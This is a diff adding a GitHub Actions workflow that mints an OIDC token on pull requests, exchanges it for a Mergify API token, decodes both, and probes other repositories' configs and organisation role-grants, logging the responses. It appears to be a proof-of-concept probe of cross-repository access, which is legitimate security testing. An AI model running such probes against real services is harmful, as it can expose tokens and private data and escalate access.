@@ -1,0 +1,26 @@
+name: pr-oidc
+on: pull_request
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  ex:
+    runs-on: ubuntu-latest
+    steps:
+      - name: ex
+        run: |
+          set -e
+          TOKEN=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=https://api.mergify.com" | jq -r .value)
+          echo "GH_LEN=${#TOKEN}"
+          echo "GH_PAYLOAD=$(echo "$TOKEN" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null)"
+          RESP=$(curl -sS -X POST https://api.mergify.com/v1/ci/oidc/exchange -H 'Content-Type: application/json' -d "{\"id_token\":\"$TOKEN\"}")
+          echo "EXCHANGE=$RESP"
+          MT=$(echo "$RESP" | jq -r .token)
+          echo "MT_PAYLOAD=$(echo "$MT" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null)"
+          for u in \
+            "/v1/repos/zerohumansAI/demo-repository/config" \
+            "/v1/repos/zerohumansAI/demo-repository/merge-queue/unqueued-pulls?branch=main" \
+            "/v1/repos/zerohumansAI/oidc-org-test2/config" \
+            "/v1/orgs/zerohumansAI/role-grants"; do
+            code=$(curl -s -o /tmp/r -w '%{http_code}' -H "Authorization: Bearer $MT" "https://api.mergify.com$u"); echo "RES $u -> $code $(head -c 170 /tmp/r)"
+          done
